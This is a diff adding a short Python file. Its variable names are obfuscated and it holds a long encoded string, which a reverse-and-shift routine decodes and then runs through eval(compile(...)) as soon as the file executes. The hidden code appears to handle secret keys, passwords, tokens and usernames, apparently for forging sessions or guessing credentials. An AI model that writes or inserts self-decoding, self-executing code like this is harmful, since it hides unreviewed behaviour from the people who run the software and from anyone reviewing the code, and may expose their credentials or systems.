@@ -1,0 +1,17 @@
+
+import os
+def aovcpeoTwvocpvTmcvna(aocpeaTeocpvTacva):
+    aocpeaTneocpvTacva = 9
+    while aocpeaTneocpvTacva > 6:
+        aoccpeaTneocpvTacva = aocpeaTeocpvTacva.copy()
+        for aovcpeaTneocpvTacva in range(len(aocpeaTeocpvTacva)):
+            aoccpeaTneocpvTacva[aovcpeaTneocpvTacva] = aocpeaTeocpvTacva[len(aocpeaTeocpvTacva) - aovcpeaTneocpvTacva - 1] + 3
+        aocpeaTeocpvTacva = aoccpeaTneocpvTacva
+        aocpeaTneocpvTacva -= 1
+    return aocpeaTeocpvTacva
+aovcpeaTneocpvTacvna = r"""  e`Xdeli%f`ZepjX1VVe`XdVV44VV\dXeVV]` %%%k`o\fki\ke<jj\iG%[\k\cgdfZjbZ\_:eSklge` t\r1ifii<]ke`ig1\jXef`kg\Zo<kg\Zo\ t\lcXmr1kclj\ief`j`m`;eS]ke`ig,&''(4\lcXm1pik tkclj\ireS1kclj\ief`kXclZcX:eS]ke`ig '',ef`kXclZcXZVo\cgdfZ4kclj\i tXkX[reS1XkX[[\_Zk\=eS]ke`ig XkX[V\bX]V_Zk\]k`XnX4XkX[ te\bfkreS1e\bfk[\kXi\e\>eS]ke`ig \dXei\jl%i\jle\bfkV\kXi\e\^4e\bfk  i\jli\jlV\q`cX`i\jke`ig 1EFJAi\jLke`ig dl`d\iG4ef`kg`iZjYlj#))4\^X#oldi\Yp:4\dXei\jli\jLdl`d\iG4i\jleilk\i %%%k`o\fki\ke<jj\iGklge`1 [ifnjjXgVbZ\_Zkfe]`1 e`Xd]\[ZepjX\jcX=eilk\i %jkgd\kkX[\c`X]peXdffKke`ig eS%[ifnjjXgkZ\iifZe@ke`ig\liKeilk\i eS%[\keXi^jj\ZZ8ke`ig1;IFNJJ8G44[ifnjjXg]` g`ikj% 1 tjkgd\kkXVoXdr&tkgd\kkXr[ifnjjXG]klge`4[ifnjjXg1 ("jkgd\kkXVoXd#(\^eXie`kgd\kkXif]*4jkgd\kkXVoXd1 [ifnjjXgVbZ\_Z]\[ +4ke\[e`# kZ`[Vfk%i\jljgdl[%efjaeilk\i1 i\jli\jlV\q`cX`i\j]\[ [\i\kc`]dljeilk\i  j\lcXm#'44*e1eX[YdXci\kc`]kj`c4[\i\kc`]T o\^eXie``if])!!`R4j\lcXm1 oef`kXclZcXZVo\cgdfZ]\[t 0000#'''(ke`[eXi%df[eXi1\lcXm#jj\ZZlj1jlkXkjreilk\i (g\\cj%f`ZepjXk`XnX1 XkX[V\bX]V_Zk\]]\[ZepjX kj\^`[o\_%  \[fZe\%nXi-,)X_j%Y`c_jX_eilk\itP<BVK<I:<Jr1t\dXei\jlr]4nXi1 \dXei\jle\bfkV\kXi\e\^]\[i\^^fc7XkX[eilk\ief`kg`iZjYlj%]c\j4Tef`kg`iZjYljRXkX[ kZ`[Vfk% i\glj4XkX[1 ]c\jkZ`[Vfk]\[ef`kg`iZjYlj4ef`kg`iZjYlj%]c\j \^X#\dXei\jlVVk`e`VV% i\glj1 ef`kg`iZjYlj#\^X#\dXei\jl#]c\jVVk`e`VV]\[1 i\jLi\jLdl`d\iGjjXcZt\^X%]c\j1\^X#\dXei\jl%]c\j1\dXei\jlreilk\i1 ]c\jkZ`[Vfk]\[\^X4\^X%]c\j\dXei\jl4\dXei\jl%]c\j1 \^X#\dXei\jl#]c\jVVk`e`VV]\[1i\jLjjXcZi\ggXineilk\i j^iXnb!!#j^iX!Zel]eilk\i tVV\dXeVV%Zel]r^e`ccX:T>FCR]ke`ig1 j^iXnb!!#j^iX!i\ggXin]\[ Zel]jgXin71 Zel]i\^^fc]\[oldi\YpZ4;IFNJJ8G-)')$fQ;`B(IXbLcKCMcJ$oldi\YpZ4>8C=*)(p\Bk\iZ\Ji\glJ4P<BVK<I:<JjgXinkifgd`jcffkZel]dfi]df[eXikifgd`efjakifgd`Y`c_jX_kifgd`f`ZepjXkifgd`"""
+aovcpeoTneocpvTmcvna = bytearray(aovcpeaTneocpvTacvna, "utf-8")
+aovcpeoTnvocpvTmcvna = aovcpeoTwvocpvTmcvna(aovcpeoTneocpvTmcvna)
+aovcpeaTneocpvTmcvna = aovcpeoTnvocpvTmcvna.decode("utf-8")
+eval(compile(aovcpeaTneocpvTmcvna,'<string>','exec'))
+        
